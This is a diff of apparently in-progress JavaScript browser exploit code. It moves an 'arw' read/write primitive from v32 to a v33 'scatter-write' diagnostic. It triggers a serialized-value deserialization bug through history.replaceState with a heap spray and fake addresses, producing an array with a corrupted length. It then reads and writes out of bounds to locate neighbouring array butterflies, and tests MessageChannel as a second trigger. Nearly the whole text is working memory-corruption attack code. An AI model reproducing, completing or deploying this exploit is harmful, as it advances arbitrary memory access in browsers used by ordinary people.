@@ -443,197 +443,205 @@ var arw = {
     var fake_addr = container_addr.add(0x10);
     logger.debug('fake_addr=' + fake_addr);
 
-    // --- SSV INNER-OBJECT CORRUPTION (v32) ---
-    // v31 bug: Test 2 reduced sprayLen by 4, breaking it. Fixed: test objects
-    // go at outer positions 3-6 WITHOUT reducing spray (spray = 65533 always).
-    // 10 attempts per test for intermittency.
+    // --- SCATTER-WRITE BUTTERFLY SCAN (v33) ---
+    // v32 proved: MC works for BigInt but MC SSV times out.
+    // TypedArrays in outer array crash deserializer.
+    //
+    // NEW APPROACH: Use OOB write to find adjacent butterfly allocations.
+    // If bmalloc pools large butterflies contiguously, pre/post-SSV arrays'
+    // butterflies might be within OOB range (B+0x80000 to B+0x280000).
 
     var _convBuf = new ArrayBuffer(8);
     var _convF64 = new Float64Array(_convBuf);
     var _convU32 = new Uint32Array(_convBuf);
 
-    function ssvWithTestObjects(testObjs) {
-      var crafted = new Array(0x10000);
-      var sprayLen = crafted.length - 3;
-      var spray = new Array(sprayLen);
-
-      spray[0] = BigInt(1);
-      spray[1] = new ArrayBuffer(0x40000);
-      spray[2] = new ArrayBuffer(0x40000);
-      for (var si = 3; si < sprayLen; si++) spray[si] = {};
-
-      crafted[0] = spray;
-      crafted[1] = {};
-      crafted[2] = crafted;
-      for (var ti = 0; ti < testObjs.length; ti++) {
-        crafted[3 + ti] = testObjs[ti];
-      }
-      crafted[crafted.length - 6] = -64000;
-
-      var ab1 = new Uint32Array(spray[1]);
-      var ab2 = new Uint32Array(spray[2]);
-      for (var j = 0; j < ab1.length; j += 2) {
-        ab1[j] = fake_addr.lo; ab1[j+1] = fake_addr.hi;
-      }
-      ab2.set(ab1);
-
-      history.replaceState(crafted, '');
-      crafted = null; spray = null; ab1 = null; ab2 = null;
-
-      var corrupted;
-      try {
-        corrupted = history.state;
-      } catch(e) {
-        history.replaceState(null, '');
-        throw new Error('deser');
-      }
-      history.replaceState(null, '');
-
-      if (corrupted.length === 0x10000) throw new Error('no-corr');
-      return corrupted;
+    // 1. Pre-allocate target arrays BEFORE SSV
+    logger.info('Allocating pre-SSV targets...');
+    var preTargets = [];
+    for (var pi = 0; pi < 3; pi++) {
+      var pt = new Array(0x10000);
+      pt[0] = 0xAA000000 + pi;
+      pt[1] = 0xAA000100 + pi;
+      pt[0x100] = 0xAA001000 + pi;
+      pt[0x1000] = 0xAA010000 + pi;
+      pt[0xFFFF] = 0xAA0F0000 + pi;
+      preTargets.push(pt);
     }
 
-    // TEST: Objects at outer positions 3-6 (spray stays 65533)
-    logger.info('=== TEST: Inner objects at outer[3..6] ===');
-    var testItems = [
-      { name: 'U32', make: function() { return new Uint32Array(256); }, expect: 256, field: 'length' },
-      { name: 'F64', make: function() { return new Float64Array(128); }, expect: 128, field: 'length' },
-      { name: 'AB',  make: function() { return new ArrayBuffer(512); }, expect: 512, field: 'byteLength' },
-      { name: 'DV',  make: function() { return new DataView(new ArrayBuffer(64)); }, expect: 64, field: 'byteLength' },
-    ];
-
+    // 2. Fire SSV
+    logger.info('Firing SSV...');
+    var corrupted = null;
     for (var att = 0; att < 10; att++) {
       try {
-        var objs = [];
-        for (var mi = 0; mi < testItems.length; mi++) objs.push(testItems[mi].make());
-        var c = ssvWithTestObjects(objs);
+        var crafted = new Array(0x10000);
+        var sprayLen = crafted.length - 3;
+        var spray = new Array(sprayLen);
+        spray[0] = BigInt(1);
+        spray[1] = new ArrayBuffer(0x40000);
+        spray[2] = new ArrayBuffer(0x40000);
+        for (var si = 3; si < sprayLen; si++) spray[si] = {};
+        crafted[0] = spray;
+        crafted[1] = {};
+        crafted[2] = crafted;
+        crafted[crafted.length - 6] = -64000;
 
-        logger.info('FIRED! (attempt ' + (att+1) + ') len=0x' + c.length.toString(16));
-
-        for (var ci = 0; ci < testItems.length; ci++) {
-          var item = testItems[ci];
-          var obj = c[3 + ci];
-          var info = item.name + ': ';
-          if (obj && typeof obj === 'object') {
-            var val = obj[item.field];
-            info += item.field + '=' + val;
-            if (val !== item.expect) info += ' CORRUPTED! (expected ' + item.expect + ')';
-            else info += ' OK';
-          } else {
-            info += 'type=' + typeof obj + ' (expected object)';
-            if (typeof obj !== 'object') info += ' TYPE_CHANGED!';
-          }
-          logger.info(info);
+        var ab1 = new Uint32Array(spray[1]);
+        var ab2 = new Uint32Array(spray[2]);
+        for (var j = 0; j < ab1.length; j += 2) {
+          ab1[j] = fake_addr.lo; ab1[j+1] = fake_addr.hi;
         }
+        ab2.set(ab1);
 
-        // Also check: can we READ/WRITE the TypedArrays?
-        var u32 = c[3];
-        if (u32 && typeof u32 === 'object' && u32.length !== undefined) {
-          try {
-            u32[0] = 0x41414141;
-            var readBack = u32[0];
-            logger.info('U32 write/read: wrote 0x41414141, read ' +
-              (readBack === 0x41414141 ? 'OK' : '0x' + readBack.toString(16)));
-          } catch(e) {
-            logger.info('U32 write/read error: ' + e.message);
-          }
-        }
-
-        // Check c[2] for reference
-        var c2t = typeof c[2];
-        logger.info('c[2]=' + c2t +
-          (c2t === 'object' ? ' isArr=' + Array.isArray(c[2]) : ''));
-
+        history.replaceState(crafted, '');
+        crafted = null; spray = null; ab1 = null; ab2 = null;
+        var c = history.state;
+        history.replaceState(null, '');
+        if (c.length === 0x10000) continue;
+        corrupted = c;
+        logger.info('SSV FIRED (att ' + (att+1) + ') len=0x' + corrupted.length.toString(16));
         break;
-      } catch(e) {
-        if ((e.message === 'no-corr' || e.message === 'deser') && att < 9) {
-          continue;
-        }
-        logger.debug('attempt ' + (att+1) + ': ' + e.message);
-      }
-      await new Promise(function(r) { setTimeout(r, 300); });
+      } catch(e) { continue; }
+      await new Promise(function(r) { setTimeout(r, 200); });
     }
 
-    // TEST 2: MessageChannel — first without BigInt to verify MC works
-    logger.info('=== TEST 2: MessageChannel basic ===');
-    var mcBasic = await new Promise(function(resolve) {
-      var to = setTimeout(function() { resolve('timeout'); }, 3000);
+    if (!corrupted) {
+      throw new Error('SSV failed 10 attempts');
+    }
+
+    // 3. Post-allocate target arrays AFTER SSV
+    logger.info('Allocating post-SSV targets...');
+    var postTargets = [];
+    for (var qi = 0; qi < 3; qi++) {
+      var qt = new Array(0x10000);
+      qt[0] = 0xBB000000 + qi;
+      qt[1] = 0xBB000100 + qi;
+      qt[0x100] = 0xBB001000 + qi;
+      qt[0x1000] = 0xBB010000 + qi;
+      qt[0xFFFF] = 0xBB0F0000 + qi;
+      postTargets.push(qt);
+    }
+
+    // 4. SCAN the OOB for target marker values
+    logger.info('Scanning OOB for target data...');
+    var hits = 0;
+    var scanPoints = [];
+
+    // Butterfly stride: each 0x10000 array has butterfly of 0x80008 bytes
+    // = 0x10001 JSValue slots. So adjacent butterflies at offsets 0x10001, 0x20002...
+    for (var stride = 0; stride < 4; stride++) {
+      var baseIdx = 0x10000 + stride * 0x10001;
+      if (baseIdx >= 0x50001) break;
+      for (var di = 0; di < 4; di++) {
+        var dataIdx = baseIdx + 1 + di;
+        if (dataIdx >= 0x50001) break;
+        var dataVal = corrupted[dataIdx];
+        if (dataVal !== undefined) {
+          scanPoints.push({ idx: dataIdx, val: dataVal, type: typeof dataVal, note: 'stride' + stride });
+        }
+      }
+    }
+
+    // Broad scan every 1024 indices
+    for (var bi = 0x10000; bi < 0x50001; bi += 1024) {
+      var bVal = corrupted[bi];
+      if (bVal !== undefined) {
+        scanPoints.push({ idx: bi, val: bVal, type: typeof bVal, note: 'broad' });
+        hits++;
+      }
+    }
+
+    if (scanPoints.length === 0) {
+      logger.info('OOB scan: ALL undefined (zeroed mmap, no overlaps)');
+    } else {
+      logger.info('OOB scan: ' + scanPoints.length + ' non-undefined hits!');
+      for (var sp = 0; sp < Math.min(scanPoints.length, 10); sp++) {
+        var p = scanPoints[sp];
+        var info = 'idx=0x' + p.idx.toString(16) + ' type=' + p.type;
+        if (p.type === 'number') {
+          info += ' val=0x' + (p.val >>> 0).toString(16);
+          if (isNaN(p.val)) info += '(NaN)';
+        } else if (p.type === 'object') {
+          info += ' isArr=' + Array.isArray(p.val);
+        }
+        info += ' (' + p.note + ')';
+        logger.info(info);
+      }
+    }
+
+    // 5. ACTIVE WRITE: Write markers to OOB, then check targets
+    logger.info('Writing OOB markers...');
+    corrupted[0x10000] = 0xCC100000;
+    corrupted[0x10001] = 0xCC100001;
+    corrupted[0x20001] = 0xCC200001;
+    corrupted[0x20002] = 0xCC200002;
+    corrupted[0x30002] = 0xCC300002;
+    corrupted[0x30003] = 0xCC300003;
+    corrupted[0x40003] = 0xCC400003;
+
+    // Check targets for OOB write hits
+    logger.info('Checking targets after OOB write...');
+    var anyCorrupted = false;
+    for (var fi = 0; fi < preTargets.length; fi++) {
+      var ft = preTargets[fi];
+      if (ft.length !== 0x10000) {
+        logger.info('PRE' + fi + ' LEN=0x' + ft.length.toString(16) + ' CORRUPTED!');
+        anyCorrupted = true;
+      }
+      if (ft[0] !== 0xAA000000 + fi) {
+        logger.info('PRE' + fi + ' [0]=' + ft[0] + ' CHANGED! (expect 0x' + (0xAA000000+fi).toString(16) + ')');
+        anyCorrupted = true;
+      }
+    }
+    for (var fi2 = 0; fi2 < postTargets.length; fi2++) {
+      var ft2 = postTargets[fi2];
+      if (ft2.length !== 0x10000) {
+        logger.info('POST' + fi2 + ' LEN=0x' + ft2.length.toString(16) + ' CORRUPTED!');
+        anyCorrupted = true;
+      }
+      if (ft2[0] !== 0xBB000000 + fi2) {
+        logger.info('POST' + fi2 + ' [0]=' + ft2[0] + ' CHANGED! (expect 0x' + (0xBB000000+fi2).toString(16) + ')');
+        anyCorrupted = true;
+      }
+    }
+
+    if (!anyCorrupted) {
+      logger.info('No target corruption (butterflies in different mmap regions)');
+    }
+
+    // 6. MC SSV without self-reference (smaller payload)
+    logger.info('=== MC SSV (no self-ref, no ABs) ===');
+    var mcNoRef = await new Promise(function(resolve) {
+      var to = setTimeout(function() { resolve('timeout'); }, 5000);
       try {
         var ch = new MessageChannel();
         ch.port1.onmessage = function(e) {
           clearTimeout(to);
-          resolve('OK data=' + JSON.stringify(e.data));
-        };
-        ch.port2.postMessage({ test: 42 });
-      } catch(e) {
-        clearTimeout(to);
-        resolve('err: ' + e.message);
-      }
-    });
-    logger.info('MC basic: ' + mcBasic);
-
-    // TEST 3: MessageChannel with BigInt (might crash/fail)
-    logger.info('=== TEST 3: MessageChannel BigInt ===');
-    var mcBI = await new Promise(function(resolve) {
-      var to2 = setTimeout(function() { resolve('timeout'); }, 3000);
-      try {
-        var ch2 = new MessageChannel();
-        ch2.port1.onmessage = function(e) {
-          clearTimeout(to2);
           try {
             var d = e.data;
-            resolve('received bi=' + d.bi + ' type=' + typeof d.bi);
-          } catch(err) {
-            resolve('handler-err: ' + err.message);
-          }
+            if (!Array.isArray(d)) { resolve('not-array: ' + typeof d); return; }
+            var info = 'len=' + d.length + '(0x' + d.length.toString(16) + ')';
+            if (d.length !== 0x10000) info += ' CORRUPTED!';
+            info += ' d0=' + typeof d[0];
+            resolve(info);
+          } catch(err) { resolve('err: ' + err.message); }
         };
-        ch2.port2.postMessage({ bi: BigInt(1) });
+        var mc = new Array(0x10000);
+        var mcSL = mc.length - 3;
+        var mcS = new Array(mcSL);
+        mcS[0] = BigInt(1);
+        for (var ms = 1; ms < mcSL; ms++) mcS[ms] = {};
+        mc[0] = mcS;
+        mc[1] = {};
+        mc[2] = 'placeholder';
+        ch.port2.postMessage(mc);
       } catch(e) {
-        clearTimeout(to2);
-        resolve('err: ' + e.message);
+        clearTimeout(to);
+        resolve('send-err: ' + e.message);
       }
     });
-    logger.info('MC BigInt: ' + mcBI);
+    logger.info('MC no-ref: ' + mcNoRef);
 
-    // TEST 4: MessageChannel SSV (only if BigInt works)
-    if (mcBI.indexOf('received') === 0) {
-      logger.info('=== TEST 4: MessageChannel SSV ===');
-      var mcSSV = await new Promise(function(resolve) {
-        var to3 = setTimeout(function() { resolve('timeout'); }, 5000);
-        try {
-          var ch3 = new MessageChannel();
-          ch3.port1.onmessage = function(e) {
-            clearTimeout(to3);
-            try {
-              var mc = e.data;
-              var info = 'len=' + mc.length + '(0x' + mc.length.toString(16) + ')';
-              if (mc.length !== 0x10000) info += ' CORRUPTED!';
-              resolve(info);
-            } catch(err) {
-              resolve('handler-err: ' + err.message);
-            }
-          };
-
-          var mcC = new Array(0x10000);
-          var mcSL = mcC.length - 3;
-          var mcS = new Array(mcSL);
-          mcS[0] = BigInt(1);
-          mcS[1] = new ArrayBuffer(0x40000);
-          mcS[2] = new ArrayBuffer(0x40000);
-          for (var ms = 3; ms < mcSL; ms++) mcS[ms] = {};
-          mcC[0] = mcS;
-          mcC[1] = {};
-          mcC[2] = mcC;
-          ch3.port2.postMessage(mcC);
-        } catch(e) {
-          clearTimeout(to3);
-          resolve('err: ' + e.message);
-        }
-      });
-      logger.info('MC SSV: ' + mcSSV);
-    }
-
-    throw new Error('v32 diagnostic complete');
+    throw new Error('v33 scatter-write diagnostic complete');
   },
   view: function(addr) {
     if (addr.eq(0)) throw new Error('Empty addr');
